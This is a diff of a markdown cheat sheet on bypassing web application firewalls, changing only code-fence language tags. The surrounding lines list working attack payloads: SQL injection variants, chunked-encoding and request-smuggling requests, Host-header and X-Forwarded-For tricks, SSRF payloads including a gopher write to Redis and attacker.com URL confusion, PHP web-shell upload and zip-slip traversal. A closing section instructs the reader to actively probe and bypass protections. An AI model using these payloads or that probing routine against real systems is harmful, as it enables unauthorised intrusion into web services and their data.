@@ -102,7 +102,7 @@ Or
 
 ### 5. HTTP Parameter Pollution
 
-```
+```http
 GET /page?id=1&id=1%20OR%201=1
 GET /page?id=1&foo=1%20OR%201=1
 GET /page?foo=1%20OR%201=1&id=1
@@ -112,7 +112,7 @@ Some WAFs check only the first parameter. Send the payload in the second.
 
 ### 6. Chunked Transfer Encoding
 
-```
+```http
 POST / HTTP/1.1
 Host: target.com
 Transfer-Encoding: chunked
@@ -129,7 +129,7 @@ reassembles them.
 
 ### 7. HTTP Request Smuggling (WAF Bypass via Desync)
 
-```
+```http
 POST / HTTP/1.1
 Host: target.com
 Content-Length: 43
@@ -162,7 +162,7 @@ curl -H "Transfer-Encoding: chunked" https://TARGET/
 
 ### 9. Payload Splitting
 
-```
+```sql
 # Split SQL across multiple parameters
 ?search=SELECT&field=*%20FROM&table=users
 
@@ -172,7 +172,7 @@ curl -H "Transfer-Encoding: chunked" https://TARGET/
 
 ### 10. Boundary Confusion
 
-```
+```text
 # Null byte
 ?id=1%00' OR '1'='1
 
@@ -235,7 +235,7 @@ Content-Type: application/json
 
 ### 14. HTTP Header Smuggling
 
-```
+```text
 # Some WAFs check Host header, not the actual URL
 GET /@target.com/path HTTP/1.1
 Host: evil.com
@@ -251,7 +251,7 @@ Host: evil.com
 
 ### 15. Rate Limit / Challenge Bypass
 
-```
+```text
 # Rotate via X-Forwarded-For
 X-Forwarded-For: 1.2.3.4
 X-Forwarded-For: 5.6.7.8
@@ -337,7 +337,7 @@ curl http://rbndr.us/make?url=127.0.0.1
 
 ### Protocol Smuggling
 
-```
+```text
 # Gopher protocol (if enabled on backend)
 gopher://127.0.0.1:6379/_SET%20pwned%20true%0D%0A
 
@@ -351,7 +351,7 @@ http://127.0.0.1#@attacker.com/
 
 ### IP Obfuscation
 
-```
+```text
 http://0177.0.0.1/ (octal)
 http://2130706433/ (decimal)
 http://0x7f000001/ (hex)
@@ -364,7 +364,7 @@ http://0177.0.0.1/ (octal leading zeros)
 
 ### MIME Type Confusion
 
-```
+```text
 Content-Type: image/jpeg
 Content-Disposition: form-data; name="file"; filename="shell.php.jpg"
 
@@ -381,7 +381,7 @@ shell.phar
 
 ### Archive-based Bypass
 
-```
+```text
 # ZIP slip with path traversal
 # Inside the ZIP:
 ../../../shell.php
@@ -395,7 +395,7 @@ shell.phar
 
 ### When WAF Blocks
 
-```
+```sql
 # Look for the specific pattern being blocked
 # Send request with only part of the payload to isolate
 curl -v "https://TARGET/?id=SELECT" # Check 1: is SELECT blocked?
@@ -407,7 +407,7 @@ curl -v "https://TARGET/?id=1=1" # Check 3: is = blocked?
 
 ### When WAF Allows But Backend Rejects
 
-```
+```sql
 # WAF didn't block but backend errored
 # This means your payload reached the backend — try different syntax
 # Error-based SQLi payloads often bypass WAFs that only look for UNION/SELECT
@@ -430,7 +430,7 @@ When you identify a potential exploitable path — a WAF rule that seems
 bypassable, an endpoint that might be accessible, a filter that seems incomplete
 — **you must actively probe to confirm or deny**. Do not speculate.
 
-```
+```text
 1. DETECT     Identify the WAF, the protection mechanism, the blocked pattern
 2. ISOLATE    Find exactly what's being blocked (which keyword, which parameter)
 3. BYPASS     Apply the right technique for the specific WAF
